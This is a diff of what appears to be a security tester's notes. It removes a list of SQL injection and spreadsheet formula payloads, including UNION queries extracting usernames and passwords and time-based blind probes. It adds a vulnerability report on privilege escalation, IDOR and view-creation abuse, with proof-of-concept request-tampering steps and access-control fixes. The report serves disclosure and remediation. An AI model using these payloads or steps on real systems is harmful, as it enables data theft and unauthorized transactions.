@@ -1,31 +1,104 @@
-=cmd|'calc'!A0
+Description
+A privilege escalation vulnerability exists in the application, allowing a lower-privileged user (Operations User) to perform actions restricted to a higher-privileged user (Technology User). These issues arise due to insufficient access control checks, allowing unauthorized users to manipulate requests and gain elevated privileges.
 
-' OR '1'='1
-1 OR 1=1
-admin' -- 
-' OR 1=1; -- 
-1' UNION SELECT null, user(), database(), version(); -- 
-1 AND SLEEP(5)
-' OR IF(1=1, SLEEP(5), 0) -- 
-1' UNION SELECT table_name FROM information_schema.tables -- 
-1' OR IF(1=1, SLEEP(5), 0) -- 
-'; SELECT IF(1=1, SLEEP(10), 0); -- 
-10' AND IF((SELECT LENGTH(user()) > 0), SLEEP(3), 0) -- 
-' AND '1'='1
-' OR '1'='2
-1' AND (SELECT CASE WHEN (1=1) THEN 'true' ELSE 'false' END)='true' -- 
-1' AND (SELECT 1/0 FROM DUAL) -- 
-' OR (SELECT COUNT(*) FROM non_existing_table) -- 
-' UNION SELECT NULL, user(), database(), version() -- 
-' UNION ALL SELECT 1,2,group_concat(column_name) FROM information_schema.columns WHERE table_name='users' -- 
-1' UNION SELECT 1, concat(username, ':', password) FROM users -- 
-1' UNION SELECT id, product_name, price FROM products WHERE price > 1000 -- 
-1' AND SLEEP(5) -- 
-' OR IF(1=1, SLEEP(5), 0) -- 
-' OR IF(LENGTH(user()) > 0, SLEEP(5), 0) -- 
-10' AND IF((SELECT COUNT(*) FROM users) > 1, SLEEP(3), 0) -- 
-' OR IF(ASCII(SUBSTRING(user(), 1, 1)) > 77, SLEEP(5), 0) -- 
-'; SELECT IF(1=1, SLEEP(5), 0); -- 
-1'; SELECT CASE WHEN (1=1) THEN pg_sleep(5) END -- 
-'; WAITFOR DELAY '00:00:05' -- 
-https://gist.github.com/mounika-cpu/0fa8a0b71c0778a003a383684acad1d0
+Unauthorized Transaction Approvals (Case 1):
+
+The Operations User can approve transactions that require Technology User approval by modifying request parameters.
+This could lead to financial fraud, data tampering, or business logic abuse.
+Unauthorized Default View Modification (Case 2):
+
+The Operations User can change the default view for a Technology User by modifying session details.
+This impacts user preferences, UI settings, and workflow configurations.
+Unauthorized Deletion of Views (Case 3):
+
+The Operations User can delete views created by a Technology User by sending a modified request.
+This could disrupt critical operations, remove essential data, or impact workflow customization.
+
+
+Fix for Case 1: Unauthorized Transaction Approvals
+Implement Role-Based Access Control (RBAC): Ensure that only a Technology User can approve transactions.
+Enforce User Identity Verification:
+Validate that the requesting user ID matches the required role before processing approvals.
+Example: Before approving a transaction, check in the backend:
+python
+Copy
+Edit
+if user.role != "Technology":
+    return {"error": "Unauthorized"}, 403
+Use Digital Signatures or Transaction-Specific Tokens:
+Each request should have a cryptographically signed token tied to the Technology User role.
+The server should verify this before approving a request.
+✅ Fix for Case 2: Unauthorized Default View Modification
+Enforce Session-Based Ownership Checks:
+Ensure the session user ID matches the view owner before allowing default view changes.
+Example backend validation:
+python
+Copy
+Edit
+if view.owner_id != session.user_id:
+    return {"error": "You do not have permission"}, 403
+Use Role-Based Validation:
+Prevent low-privileged users from modifying Technology User views.
+✅ Fix for Case 3: Unauthorized View Deletion
+Validate Ownership Before Deletion:
+Ensure only the creator of the view or an authorized admin can delete it.
+Example backend check:
+python
+Copy
+Edit
+if view.owner_id != session.user_id and session.role != "Technology":
+    return {"error": "Unauthorized action"}, 403
+Implement Logging & Audit Trails:
+Log every deletion request to detect unauthorized actions.
+Send alerts if an Operations User tries to delete a Technology User’s views.
+
+
+Proof of Concept (PoC) Steps:
+🔹Case 1: Approving a Transaction as an Operations User
+Step 1: Login as a Technology User, capture an "Approve Transaction" request.
+Step 2: Note the transaction reference number (e.g., 122280).
+Step 3: Login as an Operations User, capture another approval request.
+Step 4: Modify the reference number to 122280 and send the request.
+Step 5: The request is successfully approved, despite being an Operations User.
+
+🔹Case 2: Changing Default View as an Operations User
+Step 1: Login as a Technology User, capture the Make Default View request.
+Step 2: Logout, switch to Operations User, and replace the session token with the Technology User’s token.
+Step 3: Send the modified request.
+Step 4: The default view is changed, despite being an Operations User.
+
+🔹Case 3: Deleting Views of a Technology User as an Operations User
+Step 1: Login as a Technology User, capture a Delete View request.
+Step 2: Logout and switch to Operations User.
+Step 3: Modify the captured request with the Technology User's view ID and send it.
+Step 4: The view is deleted, despite being an Operations User.
+
+References & Best Practices
+OWASP IDOR Prevention Cheat Sheet: OWASP IDOR Guide
+OWASP Access Control Cheat Sheet: RBAC Best Practices
+
+
+
+
+
+
+
+Description:
+The application allows users to create custom views. However, due to the absence of proper rate-limiting and validation, an attacker can automate the view creation process using Burp Suite's Intruder tool. This allows a user to generate more than 500 views, leading to potential resource exhaustion and application performance degradation.
+
+Impact:
+Denial of Service (DoS): Excessive view creation may overload the database, causing slow performance or application crashes.
+Storage Consumption: Uncontrolled view creation can consume excessive disk space, affecting overall system stability.
+Bypassing Business Logic: The system may have a soft limit on view creation, but an attacker can bypass it by sending rapid requests.
+Steps to Reproduce:
+Log in to the application and navigate to the Create View section.
+Capture the request for creating a view using Burp Suite.
+Send the captured request to Burp Intruder and configure it to send multiple requests with different view names.
+Execute the attack and observe that more than 500 views are successfully created.
+Mitigation Recommendations:
+✅ Rate Limiting: Implement server-side request throttling (e.g., allow only 5 view creations per minute per user).
+✅ Enforce Business Logic: Set a hard limit on the number of views a user can create (e.g., 50 views per user).
+✅ ReCaptcha Implementation: Add CAPTCHA validation for bulk operations to prevent automated abuse.
+✅ Session & API Security: Implement nonce tokens to prevent repeated automated submissions.
+✅ Monitoring & Logging: Track suspicious activities like rapid view creation and flag potential abuse.
+
